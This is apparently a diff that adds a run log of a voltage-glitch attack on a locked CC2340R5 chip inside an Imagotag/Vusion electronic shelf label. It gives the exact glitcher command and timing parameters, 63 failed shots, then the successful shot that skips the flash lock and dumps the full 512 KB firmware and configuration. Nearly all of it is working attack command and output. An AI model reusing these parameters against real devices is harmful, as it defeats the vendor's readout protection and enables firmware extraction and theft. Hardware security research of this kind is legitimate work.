@@ -1,0 +1,213 @@
+Pico-driven, send-anchored Path-2 glitch against a locked production CC2340R5
+(Imagotag/Vusion EDG5-0210-A electronic shelf label). Single point, offset
+17960 ns / width 16 ns, up to 200 shots; stop and dump main flash + CCFG on the
+first AHB-AP OPEN. No J-Link involved.
+
+Note the steady state before the hit: from shot 2 onward the AHB-AP comes up on
+every boot (IDR=84770001) but flash reads back zero with a fault
+(FLASH0=00000000(2)) -- TOOLS mode entered, debug bus alive, flash ISOLATED by
+the FLBLCK lock. Shot 64 is the glitch landing: FLASH0=20009000(0) OPEN=1 -- the
+FLBLCK store was skipped on that boot, the vector-table initial SP (0x20009000)
+reads back, and the full 512 KB image + CCFG follow.
+
+------------------------------------------------------------------------------
+
+./glitch_host.py --port /dev/ttyACM0 --swd-pio --pipeline --pipeline-anchor send --pipeline-offset-ns 17960 --pipeline-width-ns 16 --pipeline-retries 200 --pipeline-flash flash.bin --pipeline-ccfg ccfg.bin
+[pico] CC2340-glitcher v1 clk=250MHz samp=4ns buf=10000
+[pico] SWD transport -> p1
+[pipeline] anchor=send (cmd 'K') offset=4490 samp (17960ns) width=4 samp (16ns) settle=200ms, up to 200 shot(s)
+[pipeline] shot 1/200: K DP=FAIL(3)
+[pipeline] shot 2/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 3/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 4/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 5/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 6/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 7/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 8/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 9/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 10/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 11/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 12/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 13/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 14/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 15/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 16/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 17/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 18/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 19/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 20/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 21/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 22/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 23/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 24/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 25/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 26/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 27/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 28/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 29/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 30/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 31/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 32/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 33/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 34/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 35/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 36/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 37/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 38/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 39/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 40/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 41/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 42/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 43/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 44/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 45/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 46/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 47/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 48/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 49/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 50/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 51/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 52/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 53/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 54/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 55/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 56/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 57/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 58/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 59/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 60/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 61/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 62/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 63/200: K FIRE=1 IDR=84770001(0) FLASH0=00000000(2) OPEN=0
+[pipeline] shot 64/200: K FIRE=1 IDR=84770001(0) FLASH0=20009000(0) OPEN=1
+[pipeline] *** AHB-AP OPEN *** reading flash + CCFG
+  ... 0x001000 / 0x080000
+  ... 0x002000 / 0x080000
+  ... 0x003000 / 0x080000
+  ... 0x004000 / 0x080000
+  ... 0x005000 / 0x080000
+  ... 0x006000 / 0x080000
+  ... 0x007000 / 0x080000
+  ... 0x008000 / 0x080000
+  ... 0x009000 / 0x080000
+  ... 0x00A000 / 0x080000
+  ... 0x00B000 / 0x080000
+  ... 0x00C000 / 0x080000
+  ... 0x00D000 / 0x080000
+  ... 0x00E000 / 0x080000
+  ... 0x00F000 / 0x080000
+  ... 0x010000 / 0x080000
+  ... 0x011000 / 0x080000
+  ... 0x012000 / 0x080000
+  ... 0x013000 / 0x080000
+  ... 0x014000 / 0x080000
+  ... 0x015000 / 0x080000
+  ... 0x016000 / 0x080000
+  ... 0x017000 / 0x080000
+  ... 0x018000 / 0x080000
+  ... 0x019000 / 0x080000
+  ... 0x01A000 / 0x080000
+  ... 0x01B000 / 0x080000
+  ... 0x01C000 / 0x080000
+  ... 0x01D000 / 0x080000
+  ... 0x01E000 / 0x080000
+  ... 0x01F000 / 0x080000
+  ... 0x020000 / 0x080000
+  ... 0x021000 / 0x080000
+  ... 0x022000 / 0x080000
+  ... 0x023000 / 0x080000
+  ... 0x024000 / 0x080000
+  ... 0x025000 / 0x080000
+  ... 0x026000 / 0x080000
+  ... 0x027000 / 0x080000
+  ... 0x028000 / 0x080000
+  ... 0x029000 / 0x080000
+  ... 0x02A000 / 0x080000
+  ... 0x02B000 / 0x080000
+  ... 0x02C000 / 0x080000
+  ... 0x02D000 / 0x080000
+  ... 0x02E000 / 0x080000
+  ... 0x02F000 / 0x080000
+  ... 0x030000 / 0x080000
+  ... 0x031000 / 0x080000
+  ... 0x032000 / 0x080000
+  ... 0x033000 / 0x080000
+  ... 0x034000 / 0x080000
+  ... 0x035000 / 0x080000
+  ... 0x036000 / 0x080000
+  ... 0x037000 / 0x080000
+  ... 0x038000 / 0x080000
+  ... 0x039000 / 0x080000
+  ... 0x03A000 / 0x080000
+  ... 0x03B000 / 0x080000
+  ... 0x03C000 / 0x080000
+  ... 0x03D000 / 0x080000
+  ... 0x03E000 / 0x080000
+  ... 0x03F000 / 0x080000
+  ... 0x040000 / 0x080000
+  ... 0x041000 / 0x080000
+  ... 0x042000 / 0x080000
+  ... 0x043000 / 0x080000
+  ... 0x044000 / 0x080000
+  ... 0x045000 / 0x080000
+  ... 0x046000 / 0x080000
+  ... 0x047000 / 0x080000
+  ... 0x048000 / 0x080000
+  ... 0x049000 / 0x080000
+  ... 0x04A000 / 0x080000
+  ... 0x04B000 / 0x080000
+  ... 0x04C000 / 0x080000
+  ... 0x04D000 / 0x080000
+  ... 0x04E000 / 0x080000
+  ... 0x04F000 / 0x080000
+  ... 0x050000 / 0x080000
+  ... 0x051000 / 0x080000
+  ... 0x052000 / 0x080000
+  ... 0x053000 / 0x080000
+  ... 0x054000 / 0x080000
+  ... 0x055000 / 0x080000
+  ... 0x056000 / 0x080000
+  ... 0x057000 / 0x080000
+  ... 0x058000 / 0x080000
+  ... 0x059000 / 0x080000
+  ... 0x05A000 / 0x080000
+  ... 0x05B000 / 0x080000
+  ... 0x05C000 / 0x080000
+  ... 0x05D000 / 0x080000
+  ... 0x05E000 / 0x080000
+  ... 0x05F000 / 0x080000
+  ... 0x060000 / 0x080000
+  ... 0x061000 / 0x080000
+  ... 0x062000 / 0x080000
+  ... 0x063000 / 0x080000
+  ... 0x064000 / 0x080000
+  ... 0x065000 / 0x080000
+  ... 0x066000 / 0x080000
+  ... 0x067000 / 0x080000
+  ... 0x068000 / 0x080000
+  ... 0x069000 / 0x080000
+  ... 0x06A000 / 0x080000
+  ... 0x06B000 / 0x080000
+  ... 0x06C000 / 0x080000
+  ... 0x06D000 / 0x080000
+  ... 0x06E000 / 0x080000
+  ... 0x06F000 / 0x080000
+  ... 0x070000 / 0x080000
+  ... 0x071000 / 0x080000
+  ... 0x072000 / 0x080000
+  ... 0x073000 / 0x080000
+  ... 0x074000 / 0x080000
+  ... 0x075000 / 0x080000
+  ... 0x076000 / 0x080000
+  ... 0x077000 / 0x080000
+  ... 0x078000 / 0x080000
+  ... 0x079000 / 0x080000
+  ... 0x07A000 / 0x080000
+  ... 0x07B000 / 0x080000
+  ... 0x07C000 / 0x080000
+  ... 0x07D000 / 0x080000
+  ... 0x07E000 / 0x080000
+  ... 0x07F000 / 0x080000
+  ... 0x080000 / 0x080000
+[pipeline] flash -> flash.bin  ok=True isolated_at=None
+[pipeline] ccfg  -> ccfg.bin  ok=True isolated_at=None
